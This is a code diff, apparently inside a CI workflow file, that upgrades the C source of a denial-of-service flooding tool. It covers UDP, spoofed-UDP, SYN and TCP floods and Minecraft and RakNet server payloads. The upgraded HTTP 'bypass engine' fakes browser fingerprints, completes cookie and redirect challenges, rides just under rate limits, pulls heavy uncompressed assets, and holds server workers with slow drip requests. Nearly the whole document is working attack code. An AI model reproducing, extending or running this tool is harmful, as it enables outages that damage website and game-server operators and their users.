@@ -66,22 +66,30 @@ jobs:
           #define REQ_MAX   16384
           #define PAY_MAX   1442
           #define SYN_OPTLEN 20
-          #define BSLOT     256            /* ↑ was 160 */
-          #define PAD_LEN   1024           /* ↑ was 640 */
-          #define PIPE_GET  24             /* ↑ was 8  */
-          #define PIPE_POST 8              /* ↑ was 2  */
-          #define POST_BODY 32768          /* ↑ was 8192 */
-          #define FLOW_BUDGET 2097152      /* ↑ was 262144 (2 MB) */
-          #define FLOW_LIFE   20000        /* ↑ was 8000 (20 s) */
+
+          /* ── bypass v3 engine ── */
+          #define BSLOT        256
+          #define COOKIE_MAX   2048
+          #define LINKS_MAX    32
+          #define LINK_LEN     160
+          #define PIPE_MAX     64
+          #define PIPE_MIN     2
+          #define FLOW_BUDGET  (8 * 1024 * 1024)
+          #define FLOW_LIFE    60000
+          #define RAMP_MS      45000
+          #define DRIP_LIFE    120000
+          #define SCRATCH_SZ   65536
+          #define OCT_BODY     16384
 
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
           enum { PL_RAW = 0, PL_RAKNET = 1 };
           enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5,
                  BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9 };
+          enum { SM_FLOW = 0, SM_DRIP = 1 };
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
-          static atomic_ullong g_bytes, g_events;
+          static atomic_ullong g_bytes, g_events, g_rbytes;
           static int g_tls = 0;
           #ifndef NO_TLS
           static SSL_CTX *g_ctx = NULL;
@@ -195,7 +203,7 @@ jobs:
               return m + n;
           }
 
-          /* ── plain udp / spoofed udp / syn / tcp ── unchanged ── */
+          /* ── plain udp / spoofed udp / syn / tcp ── */
 
           typedef struct { int pkt; struct sockaddr_in dst; } uarg_t;
 
@@ -384,7 +392,14 @@ jobs:
           }
 
           /* ══════════════════════════════════════════════════════════
-             BYPASS ENGINE — session resumption + aggressive pipelining
+             BYPASS ENGINE v3 — clean-traffic maximization
+             layers:
+               1. challenge completion — cookie jar + redirect following
+               2. adaptive pacing    — AIMD on pipeline depth from status codes
+               3. ramp-up             — slots ease in over RAMP_MS
+               4. fingerprint         — browser-accurate headers, identity encoding
+               5. amplification       — harvest links, pull heavy assets uncompressed
+               6. drip layer          — valid slow requests pin server workers
              ══════════════════════════════════════════════════════════ */
 
           typedef struct {
@@ -392,26 +407,39 @@ jobs:
               const char *host;
               int port;
               int strat;
+              /* per-thread smart state */
+              char cookie[COOKIE_MAX];
+              int  cookie_len;
+              char links[LINKS_MAX][LINK_LEN];
+              int  link_lens[LINKS_MAX];
+              int  nlinks;
+              char entry[LINK_LEN];
+              int  entry_len;
+              int  harvest_reads;
+              int  dirty;
+              int  pipe_cur, pipe_last;
+              long good, bad;
+              long long backoff_until;
           #ifndef NO_TLS
-              SSL_SESSION *session;   /* per-thread cached session for resumption */
+              SSL_SESSION *session;
           #endif
           } barg_t;
 
           typedef struct {
-              int fd, state, off, sent;
-              long long born, deadline;
+              int fd, state, off, sent, mode;
+              long long born, deadline, next_write, drip_next;
+              int drip_off, drip_left;
           #ifndef NO_TLS
               SSL *ssl;
           #endif
           } bslot_t;
 
-          /* TLS-only for 443, plain for 80 — removes wasted handshakes */
           static int pick_strat(int i, int port)
           {
               static const int be[]     = {4,4,4,4,4,4};
               static const int mc[]     = {1,2,1,3,6,2};
-              static const int web443[] = {8,9,8,9,8,9};   /* TLS GET / TLS POST */
-              static const int web80[]  = {5,7,5,7,5,7};   /* plain GET / POST */
+              static const int web443[] = {8,9,8,9,8,9};
+              static const int web80[]  = {5,7,5,7,5,7};
               static const int any[]    = {8,5,9,7,4,1};
               if (port == 19132 || port == 19133) return be[i % 6];
               if (port == 25565) return mc[i % 6];
@@ -438,13 +466,125 @@ jobs:
               return fd;
           }
 
-          static int build_batch(unsigned char *out, size_t cap, const char *host, int port,
-                                 int strat, unsigned *st)
-          {
-              if (strat == BP_STATUS) return mc_payload(out, host, port, 1, st);
-              if (strat == BP_LOGIN)  return mc_payload(out, host, port, 2, st);
-              if (strat == BP_LEGACY) { out[0] = 0xfe; out[1] = 0x01; return 2; }
+          /* ── response scanner: status codes, cookies, redirects, links ── */
 
+          static int ci_starts(const unsigned char *p, ssize_t n, const char *pre, int plen)
+          {
+              if (n < plen) return 0;
+              for (int i = 0; i < plen; i++) {
+                  unsigned char c = p[i];
+                  if (c >= 'A' && c <= 'Z') c = (unsigned char)(c + 32);
+                  if (c != (unsigned char)pre[i]) return 0;
+              }
+              return 1;
+          }
+
+          static void jar_add_cookie(barg_t *j, const unsigned char *v, ssize_t len)
+          {
+              if (len <= 0 || len > 255) return;
+              int need = (int)len + (j->cookie_len > 0 ? 2 : 0);
+              if (j->cookie_len + need >= COOKIE_MAX) return;
+              if (j->cookie_len > 0) {
+                  j->cookie[j->cookie_len++] = ';';
+                  j->cookie[j->cookie_len++] = ' ';
+              }
+              memcpy(j->cookie + j->cookie_len, v, (size_t)len);
+              j->cookie_len += (int)len;
+              j->dirty = 1;
+          }
+
+          static void jar_add_link(barg_t *j, const unsigned char *v, ssize_t len)
+          {
+              if (len <= 1 || len >= LINK_LEN || j->nlinks >= LINKS_MAX) return;
+              memcpy(j->links[j->nlinks], v, (size_t)len);
+              j->link_lens[j->nlinks] = (int)len;
+              j->nlinks++;
+              j->dirty = 1;
+          }
+
+          static void resp_scan(barg_t *j, const unsigned char *b, ssize_t n)
+          {
+              /* every "HTTP/1.1 xxx" in the stream feeds the AIMD controller */
+              for (ssize_t i = 0; i + 12 <= n; i++) {
+                  if (b[i] == 'H' && ci_starts(b + i, n - i, "HTTP/1.1 ", 9)) {
+                      int code = (b[i+9] - '0') * 100 + (b[i+10] - '0') * 10 + (b[i+11] - '0');
+                      if (code >= 100 && code < 600) {
+                          if (code < 400) j->good++; else j->bad++;
+                      }
+                      i += 11;
+                  }
+              }
+              if (j->harvest_reads <= 0) return;
+              j->harvest_reads--;
+
+              /* set-cookie → jar (passes cookie challenges) */
+              for (ssize_t i = 0; i + 12 < n; i++) {
+                  if (ci_starts(b + i, n - i, "set-cookie: ", 12)) {
+                      ssize_t s = i + 12, e = s;
+                      while (e < n && b[e] != '\r' && b[e] != '\n' && b[e] != ';') e++;
+                      jar_add_cookie(j, b + s, e - s);
+                      i = e;
+                  }
+              }
+              /* location → entry path (completes redirect challenges) */
+              for (ssize_t i = 0; i + 10 < n; i++) {
+                  if (ci_starts(b + i, n - i, "location: ", 10)) {
+                      ssize_t s = i + 10, e = s;
+                      while (e < n && b[e] != '\r' && b[e] != '\n') e++;
+                      ssize_t ps = s;
+                      if (e - s > 8 && (ci_starts(b + s, e - s, "https://", 8) ||
+                                       ci_starts(b + s, e - s, "http://", 7)))
+                          while (ps < e && b[ps] != '/') ps++;
+                      if (ps < e && b[ps] == '/' && (e - ps) < LINK_LEN) {
+                          memcpy(j->entry, b + ps, (size_t)(e - ps));
+                          j->entry_len = (int)(e - ps);
+                          j->harvest_reads += 2;
+                          j->dirty = 1;
+                      }
+                      i = e;
+                  }
+              }
+              /* href=/src=/action= → path pool (content-driven amplification) */
+              static const char *KP[3] = { "href=\"/", "src=\"/", "action=\"/" };
+              for (int k = 0; k < 3; k++) {
+                  int kl = (int)strlen(KP[k]);
+                  for (ssize_t i = 0; i + kl < n; i++) {
+                      if (memcmp(b + i, KP[k], (size_t)kl) == 0) {
+                          ssize_t s = i + kl - 1, e = s + 1;
+                          while (e < n && b[e] != '"' && b[e] != '\'' && b[e] != ' ' &&
+                                 b[e] != '<' && (e - s) < LINK_LEN) e++;
+                          if (e < n && b[e] == '"') jar_add_link(j, b + s, e - s);
+                          i = e;
+                      }
+                  }
+              }
+          }
+
+          /* ── request builders ── */
+
+          static int pick_path(char *dst, int cap, barg_t *j, unsigned *st)
+          {
+              int l = 0;
+              if (j->nlinks > 0 && (rnd32(st) & 1)) {
+                  int i = (int)(rnd32(st) % (unsigned)j->nlinks);
+                  l = j->link_lens[i];
+                  if (l >= cap) l = cap - 1;
+                  memcpy(dst, j->links[i], (size_t)l);
+              } else {
+                  static const char *P[] = { "/", "/index.html", "/favicon.ico", "/robots.txt",
+                      "/api/v1/status", "/assets/app.js", "/assets/style.css", "/login",
+                      "/search", "/health", "/api/v1/list", "/sitemap.xml" };
+                  int i = (int)(rnd32(st) % 12);
+                  l = (int)strlen(P[i]);
+                  if (l >= cap) l = cap - 1;
+                  memcpy(dst, P[i], (size_t)l);
+              }
+              dst[l] = 0;
+              return l;
+          }
+
+          static int build_one(unsigned char *out, size_t cap, barg_t *a, unsigned *st)
+          {
               static const char *UAS[] = {
                   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
                   "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
@@ -454,44 +594,179 @@ jobs:
               };
               const char *ua = UAS[rnd32(st) % 5];
 
-              char pad[PAD_LEN];
-              for (int i = 0; i < PAD_LEN - 1; i++) pad[i] = (char)('a' + (rnd32(st) % 26));
-              pad[PAD_LEN - 1] = 0;
+              char ck[COOKIE_MAX + 24];
+              ck[0] = 0;
+              if (a->cookie_len > 0)
+                  snprintf(ck, sizeof ck, "Cookie: %.*s\r\n", a->cookie_len, a->cookie);
 
-              int use_post = (strat == BP_POST || strat == BP_TLS_POST);
+              char path[LINK_LEN + 48];
+              int pn;
+              if (a->entry_len > 0 && (rnd32(st) & 1)) {
+                  pn = a->entry_len;
+                  if (pn >= (int)sizeof(path) - 12) pn = (int)sizeof(path) - 12;
+                  memcpy(path, a->entry, (size_t)pn);
+                  path[pn] = 0;
+              } else {
+                  pn = pick_path(path, (int)sizeof(path), a, st);
+              }
+              int has_q = 0;
+              for (int i = 0; i < pn; i++) if (path[i] == '?') { has_q = 1; break; }
+              if (!has_q) {
+                  int q = snprintf(path + pn, sizeof(path) - (size_t)pn, "?v=%08x", rnd32(st));
+                  if (q > 0) pn += q;
+              }
+
+              char pad[512];
+              int padlen = 192 + (int)(rnd32(st) % 256);
+              for (int i = 0; i < padlen; i++) pad[i] = (char)('a' + (rnd32(st) % 26));
+              pad[padlen] = 0;
+
+              int use_post = (a->strat == BP_POST || a->strat == BP_TLS_POST);
               int n = 0;
-              int reps = use_post ? PIPE_POST : PIPE_GET;
+
+              if (!use_post) {
+                  n = snprintf((char*)out, cap,
+                      "GET %s HTTP/1.1\r\n"
+                      "Host: %s\r\n"
+                      "User-Agent: %s\r\n"
+                      "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8\r\n"
+                      "Accept-Language: en-US,en;q=0.9\r\n"
+                      "Accept-Encoding: identity\r\n"
+                      "Referer: https://%s/\r\n"
+                      "sec-ch-ua: \"Not_A Brand\";v=\"8\", \"Chromium\";v=\"120\", \"Google Chrome\";v=\"120\"\r\n"
+                      "sec-ch-ua-mobile: ?0\r\n"
+                      "sec-ch-ua-platform: \"Windows\"\r\n"
+                      "Upgrade-Insecure-Requests: 1\r\n"
+                      "Sec-Fetch-Site: same-origin\r\n"
+                      "Sec-Fetch-Mode: navigate\r\n"
+                      "Sec-Fetch-User: ?1\r\n"
+                      "Sec-Fetch-Dest: document\r\n"
+                      "%s"
+                      "X-Pad: %s\r\n"
+                      "Connection: keep-alive\r\n\r\n",
+                      path, a->host, ua, a->host, ck, pad);
+                  if (n < 0 || (size_t)n >= cap) return 0;
+                  return n;
+              }
+
+              if ((rnd32(st) % 10) < 7) {
+                  /* form-encoded POST — looks like a search box submit */
+                  static const char *SORTS[] = { "recent", "popular", "top", "new" };
+                  char body[1024];
+                  int blen = snprintf(body, sizeof body,
+                      "q=%c%c%c%c%c%c%c%c&page=%u&sort=%s&ref=%08x",
+                      'a' + (rnd32(st) % 26), 'a' + (rnd32(st) % 26),
+                      'a' + (rnd32(st) % 26), 'a' + (rnd32(st) % 26),
+                      'a' + (rnd32(st) % 26), 'a' + (rnd32(st) % 26),
+                      'a' + (rnd32(st) % 26), 'a' + (rnd32(st) % 26),
+                      1 + (rnd32(st) % 40), SORTS[rnd32(st) % 4], rnd32(st));
+                  if (blen < 0) return 0;
+                  n = snprintf((char*)out, cap,
+                      "POST %s HTTP/1.1\r\n"
+                      "Host: %s\r\n"
+                      "User-Agent: %s\r\n"
+                      "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n"
+                      "Accept-Language: en-US,en;q=0.9\r\n"
+                      "Accept-Encoding: identity\r\n"
+                      "Referer: https://%s/\r\n"
+                      "Origin: https://%s\r\n"
+                      "sec-ch-ua: \"Not_A Brand\";v=\"8\", \"Chromium\";v=\"120\", \"Google Chrome\";v=\"120\"\r\n"
+                      "sec-ch-ua-mobile: ?0\r\n"
+                      "sec-ch-ua-platform: \"Windows\"\r\n"
+                      "Sec-Fetch-Site: same-origin\r\n"
+                      "Sec-Fetch-Mode: navigate\r\n"
+                      "Sec-Fetch-User: ?1\r\n"
+                      "Sec-Fetch-Dest: document\r\n"
+                      "Content-Type: application/x-www-form-urlencoded\r\n"
+                      "Content-Length: %d\r\n"
+                      "%s"
+                      "X-Pad: %s\r\n"
+                      "Connection: keep-alive\r\n\r\n"
+                      "%s",
+                      path, a->host, ua, a->host, a->host, blen, ck, pad, body);
+                  if (n < 0 || (size_t)n >= cap) return 0;
+                  return n;
+              }
+
+              /* heavy octet-stream upload */
+              n = snprintf((char*)out, cap,
+                  "POST %s HTTP/1.1\r\n"
+                  "Host: %s\r\n"
+                  "User-Agent: %s\r\n"
+                  "Accept: */*\r\n"
+                  "Accept-Language: en-US,en;q=0.9\r\n"
+                  "Accept-Encoding: identity\r\n"
+                  "Referer: https://%s/\r\n"
+                  "Origin: https://%s\r\n"
+                  "Content-Type: application/octet-stream\r\n"
+                  "Content-Length: %d\r\n"
+                  "%s"
+                  "X-Pad: %s\r\n"
+                  "Connection: keep-alive\r\n\r\n",
+                  path, a->host, ua, a->host, a->host, OCT_BODY, ck, pad);
+              if (n < 0 || (size_t)n + OCT_BODY >= cap) return 0;
+              for (int i = 0; i < OCT_BODY; i++) out[n + i] = (unsigned char)(rnd32(st) >> 24);
+              return n + OCT_BODY;
+          }
+
+          static int build_batch(unsigned char *out, size_t cap, barg_t *a, unsigned *st)
+          {
+              if (a->strat == BP_STATUS) return mc_payload(out, a->host, a->port, 1, st);
+              if (a->strat == BP_LOGIN)  return mc_payload(out, a->host, a->port, 2, st);
+              if (a->strat == BP_LEGACY) { out[0] = 0xfe; out[1] = 0x01; return 2; }
+              int reps = a->pipe_cur;
+              if (reps < 1) reps = 1;
+              if (reps > PIPE_MAX) reps = PIPE_MAX;
+              int n = 0;
               for (int r = 0; r < reps; r++) {
-                  int w;
-                  if (use_post) {
-                      w = snprintf((char*)out + n, cap - (size_t)n,
-                          "POST /?%08x HTTP/1.1\r\nHost: %s\r\n"
-                          "User-Agent: %s\r\n"
-                          "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n"
-                          "Accept-Language: en-US,en;q=0.9\r\n"
-                          "Accept-Encoding: gzip, deflate, br\r\n"
-                          "Content-Type: application/octet-stream\r\nContent-Length: %d\r\n"
-                          "X-Pad: %s\r\nConnection: keep-alive\r\n\r\n",
-                          rnd32(st), host, ua, POST_BODY, pad);
-                      if (w <= 0 || (size_t)(n + w + POST_BODY) > cap) break;
-                      n += w;
-                      for (int i = 0; i < POST_BODY; i++) out[n + i] = (unsigned char)(rnd32(st) >> 24);
-                      n += POST_BODY;
-                  } else {
-                      w = snprintf((char*)out + n, cap - (size_t)n,
-                          "GET /?%08x HTTP/1.1\r\nHost: %s\r\n"
-                          "User-Agent: %s\r\n"
-                          "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n"
-                          "Accept-Language: en-US,en;q=0.9\r\n"
-                          "Accept-Encoding: gzip, deflate, br\r\n"
-                          "X-Pad: %s\r\nConnection: keep-alive\r\n\r\n",
-                          rnd32(st), host, ua, pad);
-                      if (w <= 0 || (size_t)(n + w) > cap) break;
-                      n += w;
-                  }
+                  int w = build_one(out + n, cap - (size_t)n, a, st);
+                  if (w <= 0) break;
+                  n += w;
               }
               return n;
           }
+
+          /* drip request: a plain GET whose final CRLF arrives one byte at a time */
+          static int build_drip(unsigned char *out, size_t cap, barg_t *a, unsigned *st)
+          {
+              static const char *UAS[] = {
+                  "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+                  "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+              };
+              const char *ua = UAS[rnd32(st) % 2];
+              char ck[COOKIE_MAX + 24];
+              ck[0] = 0;
+              if (a->cookie_len > 0)
+                  snprintf(ck, sizeof ck, "Cookie: %.*s\r\n", a->cookie_len, a->cookie);
+              char pad[2048];
+              int padlen = 1400 + (int)(rnd32(st) % 500);
+              for (int i = 0; i < padlen; i++) pad[i] = (char)('a' + (rnd32(st) % 26));
+              pad[padlen] = 0;
+              int n = snprintf((char*)out, cap,
+                  "GET / HTTP/1.1\r\n"
+                  "Host: %s\r\n"
+                  "User-Agent: %s\r\n"
+                  "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n"
+                  "Accept-Language: en-US,en;q=0.9\r\n"
+                  "Accept-Encoding: identity\r\n"
+                  "Referer: https://%s/\r\n"
+                  "sec-ch-ua: \"Not_A Brand\";v=\"8\", \"Chromium\";v=\"120\", \"Google Chrome\";v=\"120\"\r\n"
+                  "sec-ch-ua-mobile: ?0\r\n"
+                  "sec-ch-ua-platform: \"Windows\"\r\n"
+                  "Upgrade-Insecure-Requests: 1\r\n"
+                  "Sec-Fetch-Site: none\r\n"
+                  "Sec-Fetch-Mode: navigate\r\n"
+                  "Sec-Fetch-User: ?1\r\n"
+                  "Sec-Fetch-Dest: document\r\n"
+                  "%s"
+                  "X-Pad: %s\r\n"
+                  "Connection: keep-alive\r\n\r\n",
+                  a->host, ua, a->host, ck, pad);
+              if (n < 0 || (size_t)n >= cap) return 0;
+              return n;
+          }
+
+          /* ── slot plumbing ── */
 
           static void slot_arm(bslot_t *s, int ep)
           {
@@ -500,6 +775,12 @@ jobs:
               e.events = EPOLLIN | EPOLLOUT;
               e.data.ptr = s;
               epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &e);
+          }
+
+          static void arm_in(bslot_t *s, int ep)
+          {
+              struct epoll_event m = { .events = EPOLLIN, .data.ptr = s };
+              epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
           }
 
           static void slot_close(bslot_t *s, int ep)
@@ -513,9 +794,10 @@ jobs:
               }
               s->fd = -1;
               s->state = 0;
+              s->mode = SM_FLOW;
           }
 
-          static void slot_open(bslot_t *s, barg_t *a, int ep, unsigned *st)
+          static void slot_open(bslot_t *s, barg_t *a, int ep, int idx, int driplen)
           {
               int is_tls = (a->strat == BP_TLS || a->strat == BP_TLS_POST);
               int big = (a->strat == BP_HTTP || a->strat == BP_POST || is_tls);
@@ -523,8 +805,13 @@ jobs:
               if (s->fd < 0) { s->state = 0; return; }
               s->off = 0;
               s->sent = 0;
+              s->mode = SM_FLOW;
               s->born = ms_now();
               s->deadline = s->born + FLOW_LIFE;
+              s->next_write = s->born;
+              s->drip_off = 0;
+              s->drip_left = 0;
+              s->drip_next = 0;
           #ifndef NO_TLS
               s->ssl = NULL;
               if (is_tls && g_ctx) {
@@ -532,59 +819,176 @@ jobs:
                   if (!s->ssl) { close(s->fd); s->fd = -1; s->state = 0; return; }
                   SSL_set_fd(s->ssl, s->fd);
                   SSL_set_tlsext_host_name(s->ssl, a->host);
-                  if (a->session) SSL_set_session(s->ssl, a->session);   /* ← resumption */
+                  if (a->session) SSL_set_session(s->ssl, a->session);
               }
           #endif
               s->state = (s->ssl ? 2 : 1);
+              int web = (a->strat == BP_HTTP || a->strat == BP_POST ||
+                        a->strat == BP_TLS || a->strat == BP_TLS_POST);
+              if (web && driplen > 2 && (idx & 7) == 7) {
+                  s->mode = SM_DRIP;
+                  s->deadline = s->born + DRIP_LIFE;
+                  s->drip_left = driplen;
+              }
               struct epoll_event e = { .events = EPOLLOUT, .data.ptr = s };
               if (epoll_ctl(ep, EPOLL_CTL_ADD, s->fd, &e) != 0) slot_close(s, ep);
+          }
+
+          static void pump(bslot_t *s, barg_t *a, int ep, unsigned char *pbuf, int plen,
+                          unsigned *st, long long now, int one_shot)
+          {
+              if (plen <= 0) return;
+              while (s->off < plen) {
+                  ssize_t w;
+          #ifndef NO_TLS
+                  if (s->ssl) {
+                      w = SSL_write(s->ssl, pbuf + s->off, (size_t)(plen - s->off));
+                      if (w <= 0) {
+                          int se = SSL_get_error(s->ssl, (int)w);
+                          if (se == SSL_ERROR_WANT_WRITE || se == SSL_ERROR_WANT_READ) { slot_arm(s, ep); return; }
+                          slot_close(s, ep); return;
+                      }
+                  } else
+          #endif
+                  {
+                      w = write(s->fd, pbuf + s->off, (size_t)(plen - s->off));
+                      if (w < 0) {
+                          if (errno == EAGAIN || errno == EWOULDBLOCK) { slot_arm(s, ep); return; }
+                          if (errno == EINTR) continue;
+                          slot_close(s, ep); return;
+                      }
+                  }
+                  s->off += (int)w;
+                  s->sent += (int)w;
+                  atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
+                  if (s->sent >= FLOW_BUDGET) { slot_close(s, ep); return; }
+              }
+              atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+              if (one_shot) {
+                  if (s->deadline > s->born + 500) s->deadline = s->born + 500;
+                  slot_arm(s, ep);
+                  return;
+              }
+              /* batch done — human-ish think time, longer when the AIMD says back off */
+              long long think = (long long)(rnd32(st) % 40);
+              if (now < a->backoff_until) think = 250;
+              s->next_write = now + think;
+              s->off = 0;
+              arm_in(s, ep);
+          }
+
+          static void drip_pump(bslot_t *s, barg_t *a, int ep, unsigned char *dripbuf,
+                               int driplen, unsigned *st, long long now)
+          {
+              (void)a; (void)driplen;
+              if (s->drip_left <= 0 || now < s->drip_next) return;
+              int chunk;
+              if (s->drip_off == 0 && s->drip_left > 2) {
+                  chunk = s->drip_left - 2;              /* everything but the final CRLF */
+                  if (chunk > 1024) chunk = 1024;
+              } else {
+                  chunk = 1 + (int)(rnd32(st) % 4);      /* then 1-4 bytes every ~1-3 s */
+              }
+              if (chunk > s->drip_left) chunk = s->drip_left;
+              ssize_t w;
+          #ifndef NO_TLS
+              if (s->ssl) w = SSL_write(s->ssl, dripbuf + s->drip_off, (size_t)chunk);
+              else
+          #endif
+              w = write(s->fd, dripbuf + s->drip_off, (size_t)chunk);
+              if (w <= 0) { slot_close(s, ep); return; }
+              s->drip_off += (int)w;
+              s->drip_left -= (int)w;
+              atomic_fetch_add_explicit(&g_bytes, (ull)w, memory_order_relaxed);
+              s->drip_next = now + 900 + (long long)(rnd32(st) % 2100);
+          }
+
+          static int ramp_active(long long t0)
+          {
+              long long el = ms_now() - t0;
+              double f = el >= RAMP_MS ? 1.0 : (double)el / (double)RAMP_MS;
+              int n = (int)(BSLOT * (0.25 + 0.75 * f));
+              if (n < 4) n = 4;
+              if (n > BSLOT) n = BSLOT;
+              return n;
           }
 
           static void *bypass_loop(void *p)
           {
               barg_t *a = (barg_t*)p;
               int one_shot = (a->strat == BP_STATUS || a->strat == BP_LOGIN || a->strat == BP_LEGACY);
-              size_t pcap = 524288;   /* 512 KB — fits 8 × 32 KB POST bodies + headers */
+              int web = (a->strat == BP_HTTP || a->strat == BP_POST ||
+                         a->strat == BP_TLS || a->strat == BP_TLS_POST);
 
-              unsigned char *pbuf = (unsigned char*)malloc(pcap);
+              size_t pcap = (size_t)2 << 20;
+              unsigned char *pbuf   = (unsigned char*)malloc(pcap);
+              unsigned char *scratch = (unsigned char*)malloc(SCRATCH_SZ);
+              unsigned char *dripbuf = (unsigned char*)malloc(4096);
               bslot_t *sl = (bslot_t*)calloc(BSLOT, sizeof(bslot_t));
-              if (!pbuf || !sl) { free(pbuf); free(sl); return NULL; }
+              if (!pbuf || !scratch || !dripbuf || !sl) {
+                  free(pbuf); free(scratch); free(dripbuf); free(sl);
+                  return NULL;
+              }
               int ep = epoll_create1(0);
-              if (ep < 0) { free(pbuf); free(sl); return NULL; }
+              if (ep < 0) {
+                  free(pbuf); free(scratch); free(dripbuf); free(sl);
+                  return NULL;
+              }
 
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
-              int plen = build_batch(pbuf, pcap, a->host, a->port, a->strat, &st);
-              long long rebuilt = ms_now();
+              long long t0 = ms_now();
 
-              for (int i = 0; i < BSLOT; i++) { sl[i].fd = -1; slot_open(&sl[i], a, ep, &st); }
+              a->pipe_cur = one_shot ? 1 : 8;
+              a->pipe_last = 0;
+              int plen = build_batch(pbuf, pcap, a, &st);
+              long long rebuilt = ms_now(), last_aimd = ms_now();
+
+              int driplen = 0;
+              if (web) driplen = build_drip(dripbuf, 4096, a, &st);
+
+              for (int i = 0; i < BSLOT; i++) { sl[i].fd = -1; sl[i].state = 0; }
+              int act = one_shot ? BSLOT : ramp_active(t0);
+              for (int i = 0; i < act; i++) slot_open(&sl[i], a, ep, i, driplen);
 
               struct epoll_event evs[256];
-              unsigned char junk[16384];
 
               while (g_run) {
-                  int n = epoll_wait(ep, evs, 256, 5);   /* 5 ms tick (was 30 ms) */
+                  int nev = epoll_wait(ep, evs, 256, 5);
                   long long now = ms_now();
 
-                  if (!one_shot && now - rebuilt > 5000) {   /* rebuild every 5 s (was 20 s) */
-                      plen = build_batch(pbuf, pcap, a->host, a->port, a->strat, &st);
+                  /* AIMD: find and ride just under the per-source rate limit */
+                  if (!one_shot && now - last_aimd >= 500) {
+                      if (a->bad > 3 && a->bad > a->good / 8) {
+                          a->pipe_cur /= 2;
+                          if (a->pipe_cur < PIPE_MIN) a->pipe_cur = PIPE_MIN;
+                          a->backoff_until = now + 400;
+                      } else if (a->good > 0 && a->pipe_cur < PIPE_MAX) {
+                          a->pipe_cur++;
+                      }
+                      a->good = 0; a->bad = 0;
+                      last_aimd = now;
+                  }
+                  /* rebuild batch when cookies/links arrive or depth changes */
+                  if (!one_shot && (a->dirty || a->pipe_cur != a->pipe_last || now - rebuilt > 4000)) {
+                      a->dirty = 0;
+                      a->pipe_last = a->pipe_cur;
+                      plen = build_batch(pbuf, pcap, a, &st);
                       rebuilt = now;
                   }
 
-                  for (int i = 0; i < n; i++) {
+                  for (int i = 0; i < nev; i++) {
                       bslot_t *s = (bslot_t*)evs[i].data.ptr;
+                      if (!s || s->fd < 0) continue;
                       uint32_t e = evs[i].events;
-                      if (s->fd < 0) { s->state = 0; continue; }
 
-                      int ready = 0;
                       if (s->state == 1) {
-                          int err = 0; socklen_t el = sizeof err;
                           if (e & (EPOLLERR | EPOLLHUP)) { slot_close(s, ep); continue; }
                           if (!(e & EPOLLOUT)) continue;
+                          int err = 0; socklen_t el = sizeof err;
                           if (getsockopt(s->fd, SOL_SOCKET, SO_ERROR, &err, &el) != 0 || err) {
                               slot_close(s, ep); continue;
                           }
                           s->state = 3;
-                          ready = 1;
                       }
           #ifndef NO_TLS
                       else if (s->state == 2) {
@@ -592,8 +996,6 @@ jobs:
                           int r = SSL_connect(s->ssl);
                           if (r == 1) {
                               s->state = 3;
-                              ready = 1;
-                              /* ← persist session for the NEXT connection */
                               SSL_SESSION *ns = SSL_get1_session(s->ssl);
                               if (ns) {
                                   if (a->session) SSL_SESSION_free(a->session);
@@ -601,99 +1003,87 @@ jobs:
                               }
                           } else {
                               int se = SSL_get_error(s->ssl, r);
-                              if (se == SSL_ERROR_WANT_READ) {
-                                  struct epoll_event m = { .events = EPOLLIN, .data.ptr = s };
-                                  epoll_ctl(ep, EPOLL_CTL_MOD, s->fd, &m);
-                              } else if (se == SSL_ERROR_WANT_WRITE) slot_arm(s, ep);
-                              else slot_close(s, ep);
+                              if (se == SSL_ERROR_WANT_READ)       arm_in(s, ep);
+                              else if (se == SSL_ERROR_WANT_WRITE)  slot_arm(s, ep);
+                              else                                  slot_close(s, ep);
                               continue;
                           }
                       }
           #endif
-                      else if (s->state == 3) ready = 1;
-                      if (!ready) continue;
-
+                      if (s->state != 3 || s->fd < 0) continue;
                       if (e & (EPOLLERR | EPOLLHUP)) { slot_close(s, ep); continue; }
 
                       if (e & EPOLLIN) {
                           ssize_t r;
           #ifndef NO_TLS
-                          if (s->ssl) r = SSL_read(s->ssl, junk, sizeof junk);
+                          if (s->ssl) r = SSL_read(s->ssl, scratch, SCRATCH_SZ);
                           else
           #endif
-                          r = read(s->fd, junk, sizeof junk);
+                          r = read(s->fd, scratch, SCRATCH_SZ);
                           if (r == 0) { slot_close(s, ep); continue; }
+                          if (r > 0) {
+                              atomic_fetch_add_explicit(&g_rbytes, (ull)r, memory_order_relaxed);
+                              resp_scan(a, scratch, r);
           #ifndef NO_TLS
-                          /* TLS 1.3 tickets arrive post-handshake — capture them here */
-                          if (s->ssl && r > 0) {
-                              SSL_SESSION *ns = SSL_get1_session(s->ssl);
-                              if (ns) {
-                                  if (a->session) SSL_SESSION_free(a->session);
-                                  a->session = ns;
+                              if (s->ssl) {
+                                  SSL_SESSION *ns = SSL_get1_session(s->ssl);
+                                  if (ns) {
+                                      if (a->session) SSL_SESSION_free(a->session);
+                                      a->session = ns;
+                                  }
                               }
-                          }
           #endif
